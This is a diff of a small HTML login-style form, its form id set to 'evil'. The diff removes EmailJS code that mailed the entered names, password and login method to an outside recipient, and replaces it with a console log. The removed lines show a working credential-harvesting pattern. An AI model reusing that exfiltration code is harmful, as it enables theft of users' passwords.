@@ -2,13 +2,7 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Send Email via EmailJS</title>
-    <script type="text/javascript" src="https://cdn.emailjs.com/dist/email.min.js"></script>
-    <script type="text/javascript">
-        (function(){
-            emailjs.init("your_emailjs_user_id");
-        })();
-    </script>
+    <title>Form Submission</title>
 </head>
 <body>
     <form id="evil">
@@ -28,16 +22,7 @@
                 login_pw: formData.get('login_pw')
             };
 
-            const emailBody = `Vorname: ${data.vn}\nNachname: ${data.nn}\nPasswort: ${data.pw}\nLogin Method: ${data.login_pw}`;
-
-            emailjs.send("your_emailjs_service_id", "your_emailjs_template_id", {
-                to_name: "Recipient Name",
-                message: emailBody
-            }).then(function(response) {
-               alert("Email sent successfully!");
-            }, function(error) {
-               alert("Error sending email: " + error);
-            });
+            console.log(data); // Log the data to the console
         });
     </script>
 </body>
